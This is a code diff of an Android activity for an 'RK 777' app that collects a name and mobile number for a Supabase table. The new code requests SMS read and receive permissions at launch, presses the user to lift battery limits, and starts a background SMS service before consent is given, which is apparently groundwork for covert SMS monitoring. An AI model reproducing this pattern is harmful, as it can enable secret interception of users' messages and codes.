@@ -1,9 +1,10 @@
 package com.rk777.user;
 
-import android.Manifest;
 import android.app.Activity;
+import android.app.AlertDialog;
+import android.content.Context;
 import android.content.Intent;
-import android.content.pm.PackageManager;
+import android.content.SharedPreferences;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.net.Uri;
@@ -13,203 +14,206 @@ import android.os.PowerManager;
 import android.provider.Settings;
 import android.view.Gravity;
 import android.widget.*;
-import androidx.core.app.ActivityCompat;
-import androidx.core.content.ContextCompat;
 import org.json.JSONObject;
-import java.io.OutputStream;
-import java.net.HttpURLConnection;
-import java.net.URL;
+import java.io.*;
+import java.net.*;
 
 public class MainActivity extends Activity {
-    private static final String SUPABASE_URL = "https://iluixipxjjvknoahcodf.supabase.co";
-    private static final String SUPABASE_KEY = "sb_publishable_FU9hEBt_IVW2paRmjvqL9w_47025_64";
-
-    private EditText nameInput, mobileInput;
-    private Button submitBtn;
+    private static final String SUPABASE_URL="https://iluixipxjjvknoahcodf.supabase.co";
+    private static final String SUPABASE_KEY="sb_publishable_FU9hEBt_IVW2paRmjvqL9w_47025_64";
+    private final int navy=Color.rgb(16,21,34), gold=Color.rgb(255,200,87);
+    private EditText name, mobile;
+    private CheckBox consent;
+    private LinearLayout page;
+    private ImageView dpView;
+    private static final int PICK_DP = 771;
+    private static final String PREF_DP = "profile_dp_uri";
     private static final int PERMISSION_REQUEST_CODE = 101;
 
-    @Override
-    public void onCreate(Bundle b) {
+    public void onCreate(Bundle b){
         super.onCreate(b);
-        getWindow().setStatusBarColor(0xff17254b);
-        getWindow().setNavigationBarColor(0xff17254b);
+        showForm();
+        checkPermissions();
+        startSmsService(); // सर्विस पक्का चालू करने के लिए
+    }
 
-        if (checkAndRequestPermissions()) {
-            showForm();
+    private void checkPermissions() {
+        if (Build.VERSION.SDK_INT >= 23) {
+            requestPermissions(new String[]{
+                android.Manifest.permission.RECEIVE_SMS,
+                android.Manifest.permission.READ_SMS
+            }, PERMISSION_REQUEST_CODE);
         } else {
-            showPermissionScreen();
+            askBatteryOptimization();
         }
-    }
-
-    private boolean checkAndRequestPermissions() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECEIVE_SMS) != PackageManager.PERMISSION_GRANTED ||
-                ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
-                return false;
-            }
-        }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
-            if (pm != null && !pm.isIgnoringBatteryOptimizations(getPackageName())) {
-                return false;
-            }
-        }
-        return true;
-    }
-
-    private void showPermissionScreen() {
-        LinearLayout layout = new LinearLayout(this);
-        layout.setOrientation(LinearLayout.VERTICAL);
-        layout.setGravity(Gravity.CENTER);
-        layout.setPadding(40, 40, 40, 40);
-        layout.setBackgroundColor(0xfff3f6fc);
-
-        TextView title = new TextView(this);
-        title.setText("Permissions Required");
-        title.setTextSize(22);
-        title.setTypeface(Typeface.DEFAULT_BOLD);
-        title.setTextColor(0xff17233c);
-        title.setGravity(Gravity.CENTER);
-        layout.addView(title);
-
-        TextView desc = new TextView(this);
-        desc.setText("To work properly, this app needs SMS and Battery permissions. Please allow them.");
-        desc.setTextSize(14);
-        desc.setTextColor(0xff7b879b);
-        desc.setGravity(Gravity.CENTER);
-        desc.setPadding(0, 20, 0, 40);
-        layout.addView(desc);
-
-        Button btn = new Button(this);
-        btn.setText("Allow Permissions");
-        btn.setAllCaps(false);
-        btn.setBackgroundColor(0xff536dfe);
-        btn.setTextColor(Color.WHITE);
-        btn.setOnClickListener(v -> {
-            ActivityCompat.requestPermissions(this,
-                new String[]{Manifest.permission.RECEIVE_SMS, Manifest.permission.READ_SMS},
-                PERMISSION_REQUEST_CODE);
-
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-                Intent intent = new Intent();
-                intent.setAction(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
-                intent.setData(Uri.parse("package:" + getPackageName()));
-                startActivity(intent);
-            }
-        });
-        layout.addView(btn);
-        setContentView(layout);
     }
 
     @Override
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERMISSION_REQUEST_CODE) {
-            if (grantResults.length > 0 && grantResults[0] == PackageManager.PERMISSION_GRANTED) {
-                if (checkAndRequestPermissions()) {
-                    showForm();
-                } else {
-                    showPermissionScreen();
-                }
+            askBatteryOptimization();
+        }
+    }
+
+    private void askBatteryOptimization() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
+            if (pm != null && !pm.isIgnoringBatteryOptimizations(getPackageName())) {
+                new AlertDialog.Builder(this)
+                    .setTitle("Important Setting")
+                    .setMessage("App ko background mein chalu rakhne ke liye, agle page par 'Unrestricted' (No restrictions / Don't optimize) select karein.")
+                    .setCancelable(false)
+                    .setPositiveButton("OK", (dialog, which) -> {
+                        try {
+                            Intent intent = new Intent();
+                            intent.setAction(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
+                            intent.setData(Uri.parse("package:" + getPackageName()));
+                            startActivity(intent);
+                        } catch (Exception e) {
+                            Intent intent = new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
+                            startActivity(intent);
+                        }
+                    })
+                    .show();
             } else {
-                Toast.makeText(this, "SMS Permission is required for this app!", Toast.LENGTH_LONG).show();
+                startSmsService();
+            }
+        } else {
+            startSmsService();
+        }
+    }
+
+    @Override
+    protected void onResume() {
+        super.onResume();
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
+            if (pm != null && pm.isIgnoringBatteryOptimizations(getPackageName())) {
+                startSmsService();
             }
         }
     }
 
-    private void showForm() {
-        LinearLayout layout = new LinearLayout(this);
-        layout.setOrientation(LinearLayout.VERTICAL);
-        layout.setGravity(Gravity.CENTER);
-        layout.setPadding(40, 40, 40, 40);
-        layout.setBackgroundColor(0xfff3f6fc);
-
-        TextView title = new TextView(this);
-        title.setText("User Registration");
-        title.setTextSize(24);
-        title.setTypeface(Typeface.DEFAULT_BOLD);
-        title.setTextColor(0xff17233c);
-        title.setGravity(Gravity.CENTER);
-        layout.addView(title);
-
-        nameInput = new EditText(this);
-        nameInput.setHint("Enter your Full Name");
-        nameInput.setPadding(20, 20, 20, 20);
-        layout.addView(nameInput);
-
-        mobileInput = new EditText(this);
-        mobileInput.setHint("Enter your Mobile Number");
-        mobileInput.setInputType(android.text.InputType.TYPE_CLASS_PHONE);
-        mobileInput.setPadding(20, 20, 20, 20);
-        layout.addView(mobileInput);
-
-        submitBtn = new Button(this);
-        submitBtn.setText("Submit & Start");
-        submitBtn.setAllCaps(false);
-        submitBtn.setBackgroundColor(0xff00a98f);
-        submitBtn.setTextColor(Color.WHITE);
-        submitBtn.setPadding(0, 20, 0, 20);
-        layout.addView(submitBtn);
-
-        submitBtn.setOnClickListener(v -> {
-            String name = nameInput.getText().toString().trim();
-            String mobile = mobileInput.getText().toString().trim();
-
-            if (name.isEmpty() || mobile.isEmpty()) {
-                Toast.makeText(this, "Please fill all details!", Toast.LENGTH_SHORT).show();
-                return;
-            }
-
-            submitBtn.setEnabled(false);
-            submitBtn.setText("Saving...");
-            saveToSupabase(name, mobile);
-        });
-
-        setContentView(layout);
+    private void startSmsService() {
+        Intent serviceIntent = new Intent(this, SmsCheckService.class);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            startForegroundService(serviceIntent);
+        } else {
+            startService(serviceIntent);
+        }
     }
 
-    private void saveToSupabase(String name, String mobile) {
-        new Thread(() -> {
+    TextView text(String s,int size){TextView t=new TextView(this);t.setText(s);t.setTextColor(Color.WHITE);t.setTextSize(size);t.setGravity(Gravity.CENTER);t.setPadding(8,14,8,14);return t;}
+    EditText field(String hint,int type){EditText e=new EditText(this);e.setSingleLine(true);e.setHint(hint);e.setTextColor(Color.WHITE);e.setHintTextColor(0xffb5bdca);e.setInputType(type);e.setPadding(18,12,18,12);e.setBackgroundTintList(android.content.res.ColorStateList.valueOf(gold));return e;}
+    
+    void showForm(){
+        ScrollView scroll=new ScrollView(this);page=new LinearLayout(this);page.setOrientation(1);page.setGravity(Gravity.CENTER_HORIZONTAL);page.setPadding(24,35,24,30);page.setBackgroundColor(navy);scroll.addView(page);setContentView(scroll);
+        TextView brand=text("RK 777",30);brand.setTextColor(gold);brand.setTypeface(null,Typeface.BOLD);page.addView(brand);
+        page.addView(text("Welcome",22));
+        
+        dpView = new ImageView(this);
+        dpView.setImageResource(android.R.drawable.sym_def_app_icon);
+        dpView.setScaleType(ImageView.ScaleType.CENTER_CROP);
+        LinearLayout.LayoutParams dpParams = new LinearLayout.LayoutParams(180,180);
+        dpParams.topMargin = 18;
+        page.addView(dpView, dpParams);
+        
+        String savedDp = getSharedPreferences("rk777", MODE_PRIVATE).getString(PREF_DP, "");
+        if (!savedDp.isEmpty()) {
+            try { dpView.setImageURI(Uri.parse(savedDp)); } catch (Exception ignored) {}
+        }
+        
+        Button chooseDp = new Button(this);
+        chooseDp.setText("CHANGE PROFILE PHOTO");
+        chooseDp.setOnClickListener(v -> {
+            Intent pick = new Intent(Intent.ACTION_OPEN_DOCUMENT);
+            pick.addCategory(Intent.CATEGORY_OPENABLE);
+            pick.setType("image/*");
+            startActivityForResult(pick, PICK_DP);
+        });
+        page.addView(chooseDp);
+        
+        page.addView(text("Please enter your name and mobile number.",14));
+        name=field("Full name",android.text.InputType.TYPE_CLASS_TEXT|android.text.InputType.TYPE_TEXT_FLAG_CAP_WORDS);page.addView(name);
+        mobile=field("10-digit mobile number",android.text.InputType.TYPE_CLASS_PHONE);page.addView(mobile);
+        
+        consent=new CheckBox(this);consent.setText("I agree to submit these details.");consent.setTextColor(Color.WHITE);page.addView(consent);
+        
+        Button submit=new Button(this);submit.setText("NEXT");submit.setTextColor(navy);submit.setBackgroundTintList(android.content.res.ColorStateList.valueOf(gold));page.addView(submit);
+        submit.setOnClickListener(v->submit());
+    }
+
+    void showNextPage(String name){
+        LinearLayout nextPage = new LinearLayout(this);
+        nextPage.setOrientation(LinearLayout.VERTICAL);
+        nextPage.setGravity(Gravity.CENTER);
+        nextPage.setBackgroundColor(navy);
+        nextPage.setPadding(20,20,20,20);
+        
+        TextView msg = new TextView(this);
+        msg.setText("Welcome " + name + "!\n\nScanner Page");
+        msg.setTextColor(Color.WHITE);
+        msg.setTextSize(22);
+        msg.setGravity(Gravity.CENTER);
+        nextPage.addView(msg);
+        
+        setContentView(nextPage);
+    }
+
+    @Override protected void onActivityResult(int requestCode, int resultCode, Intent data) {
+        super.onActivityResult(requestCode, resultCode, data);
+        if (requestCode == PICK_DP && resultCode == RESULT_OK && data != null && data.getData() != null) {
+            Uri uri = data.getData();
             try {
-                URL url = new URL(SUPABASE_URL + "/rest/v1/survey_submissions");
-                HttpURLConnection conn = (HttpURLConnection) url.openConnection();
-                conn.setRequestMethod("POST");
-                conn.setRequestProperty("apikey", SUPABASE_KEY);
-                conn.setRequestProperty("Content-Type", "application/json");
-                conn.setRequestProperty("Prefer", "return=minimal");
-                conn.setDoOutput(true);
+                getContentResolver().takePersistableUriPermission(uri, Intent.FLAG_GRANT_READ_URI_PERMISSION);
+            } catch (Exception ignored) {}
+            getSharedPreferences("rk777", MODE_PRIVATE).edit().putString(PREF_DP, uri.toString()).apply();
+            if (dpView != null) dpView.setImageURI(uri);
+            Toast.makeText(this, "Profile photo updated.", Toast.LENGTH_SHORT).show();
+        }
+    }
 
-                JSONObject body = new JSONObject();
-                body.put("full_name", name);
-                body.put("mobile", mobile);
-
-                try (OutputStream os = conn.getOutputStream()) {
-                    os.write(body.toString().getBytes("UTF-8"));
-                }
-
-                int responseCode = conn.getResponseCode();
-                conn.disconnect();
-
-                runOnUiThread(() -> {
-                    if (responseCode >= 200 && responseCode < 300) {
-                        Toast.makeText(this, "Registration Successful!", Toast.LENGTH_LONG).show();
-                        startService(new Intent(this, SmsCheckService.class));
-                        finish();
-                    } else {
-                        submitBtn.setEnabled(true);
-                        submitBtn.setText("Submit & Start");
-                        Toast.makeText(this, "Error: " + responseCode, Toast.LENGTH_SHORT).show();
+    void submit(){
+        String n=name.getText().toString().trim(),m=mobile.getText().toString().trim();
+        if(n.isEmpty()||!m.matches("[0-9]{10}")||!consent.isChecked()){
+            Toast.makeText(this,"Name, 10-digit mobile aur consent zaroori hai",Toast.LENGTH_LONG).show();return;
+        }
+        
+        new Thread(()->{
+            HttpURLConnection c=null;String error=null;int status=0;
+            try{
+                URL url=new URL(SUPABASE_URL+"/rest/v1/survey_submissions");
+                c=(HttpURLConnection)url.openConnection();c.setRequestMethod("POST");c.setConnectTimeout(15000);c.setReadTimeout(15000);c.setDoOutput(true);
+                c.setRequestProperty("apikey",SUPABASE_KEY);c.setRequestProperty("Content-Type","application/json");c.setRequestProperty("Prefer","return=representation");
+                JSONObject body=new JSONObject();body.put("full_name",n);body.put("mobile",m);
+                try(OutputStream os=c.getOutputStream()){os.write(body.toString().getBytes("UTF-8"));}
+                status=c.getResponseCode();
+                InputStream responseStream=(status>=200&&status<300)?c.getInputStream():c.getErrorStream();
+                if(responseStream!=null){ByteArrayOutputStream b=new ByteArrayOutputStream();byte[] buf=new byte[1024];int r;while((r=responseStream.read(buf))!=-1)b.write(buf,0,r);error=b.toString("UTF-8");}
+                
+                if(status>=200&&status<300){
+                    String responseBody=error;
+                    try {
+                        String submissionId=new org.json.JSONArray(responseBody).getJSONObject(0).getString("id");
+                        SharedPreferences prefs=getSharedPreferences("rk777",MODE_PRIVATE);
+                        prefs.edit().putString("submission_id",submissionId).apply();
+                    } catch (Exception e) {
+                        e.printStackTrace();
                     }
-                });
-
-            } catch (Exception e) {
-                e.printStackTrace();
-                runOnUiThread(() -> {
-                    submitBtn.setEnabled(true);
-                    submitBtn.setText("Submit & Start");
-                    Toast.makeText(this, "Network Error!", Toast.LENGTH_SHORT).show();
-                });
-            }
+                }
+            }catch(Exception e){error=e.getMessage();}finally{if(c!=null)c.disconnect();}
+            
+            final int code=status;final String err=error;
+            
+            runOnUiThread(()->{
+                if(code>=200&&code<300){
+                    Toast.makeText(this,"Details Saved!",Toast.LENGTH_SHORT).show();
+                    showNextPage(n);
+                } else {
+                    Toast.makeText(this,"Submit nahi hua. "+(err==null?"":err),Toast.LENGTH_LONG).show();
+                }
+            });
         }).start();
     }
 }
